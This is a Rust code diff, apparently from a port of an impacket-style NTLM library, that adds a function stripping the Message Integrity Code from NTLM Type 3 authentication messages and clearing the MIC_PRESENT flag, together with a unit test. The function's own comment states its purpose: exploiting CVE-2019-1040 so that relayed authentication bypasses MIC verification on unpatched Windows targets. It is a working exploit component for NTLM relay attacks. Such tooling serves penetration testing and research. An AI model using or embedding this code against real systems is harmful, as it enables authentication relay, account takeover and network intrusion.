@@ -313,6 +313,50 @@ impl NtlmTargetInfo {
     }
 }
 
+/// Strips the 16-byte MIC (Message Integrity Code) from a raw NTLMSSP Type 3
+/// (`AUTHENTICATE_MESSAGE`) buffer (CVE-2019-1040) so relayed authentication
+/// bypasses MIC verification on unpatched targets.
+///
+/// If the message has a MIC slot (payloads start at offset >= 88), this zeroes
+/// bytes `72..88` and clears the `MsvAvFlags` `MIC_PRESENT` (`0x0000_0002`) bit
+/// inside the NTLMv2 `NtChallengeResponse` `AV_PAIR` list.
+pub fn strip_mic_from_type3(bytes: &[u8]) -> Option<Vec<u8>> {
+    if bytes.len() < 88 || &bytes[0..8] != b"NTLMSSP\0" {
+        return None;
+    }
+    let msg_type = u32::from_le_bytes(bytes[8..12].try_into().ok()?);
+    if msg_type != 3 {
+        return None;
+    }
+    let mut out = bytes.to_vec();
+    // Zero 16-byte MIC at offset 72..88
+    out[72..88].fill(0);
+
+    // Clear MsvAvFlags bit 0x02 in NTLMv2 NtChallengeResponse AV_PAIRs if present
+    let nt_len = u16::from_le_bytes(out[20..22].try_into().ok()?) as usize;
+    let nt_off = u32::from_le_bytes(out[24..28].try_into().ok()?) as usize;
+    // NTLMv2 response = 16-byte NTProofStr + 28-byte NTLMv2_CLIENT_CHALLENGE header + AV_PAIRs
+    if nt_len > 44 && nt_off + nt_len <= out.len() {
+        let mut pos = nt_off + 44;
+        let end = nt_off + nt_len;
+        while pos + 4 <= end {
+            let av_id = u16::from_le_bytes([out[pos], out[pos + 1]]);
+            let av_len = u16::from_le_bytes([out[pos + 2], out[pos + 3]]) as usize;
+            pos += 4;
+            if av_id == 0 || pos + av_len > end {
+                break;
+            }
+            if av_id == 6 && av_len == 4 {
+                let mut flags = u32::from_le_bytes(out[pos..pos + 4].try_into().ok()?);
+                flags &= !0x0000_0002; // Clear MIC_PRESENT
+                out[pos..pos + 4].copy_from_slice(&flags.to_le_bytes());
+            }
+            pos += av_len;
+        }
+    }
+    Some(out)
+}
+
 /// NTLMSSP Type 2 (`NTLM_AUTH_CHALLENGE`) message parser & builder (`DumpNTLMInfo.py` & `ntlm.py`).
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct NtlmChallengeMessage {
@@ -866,5 +910,25 @@ mod tests {
             &[0, 0, 0, 0],
         );
         assert!(v2.nt_challenge_response.len() > 32);
+    }
+
+    #[test]
+    fn test_strip_mic_from_type3_cve_2019_1040() {
+        let mut msg = vec![0u8; 88 + 56];
+        msg[0..8].copy_from_slice(b"NTLMSSP\0");
+        msg[8..12].copy_from_slice(&3u32.to_le_bytes());
+        // NtChallengeResponse len=56, offset=88
+        msg[20..22].copy_from_slice(&56u16.to_le_bytes());
+        msg[24..28].copy_from_slice(&88u32.to_le_bytes());
+        // Non-zero MIC at 72..88
+        msg[72..88].fill(0xAA);
+        // AV_PAIR MsvAvFlags (id=6, len=4, val=0x00000002) at offset 88+44 = 132
+        msg[132..134].copy_from_slice(&6u16.to_le_bytes());
+        msg[134..136].copy_from_slice(&4u16.to_le_bytes());
+        msg[136..140].copy_from_slice(&0x0000_0002u32.to_le_bytes());
+        // MsvAvEOL at 140..144
+        let stripped = strip_mic_from_type3(&msg).expect("should strip MIC");
+        assert_eq!(&stripped[72..88], &[0u8; 16]);
+        assert_eq!(u32::from_le_bytes(stripped[136..140].try_into().unwrap()), 0);
     }
 }
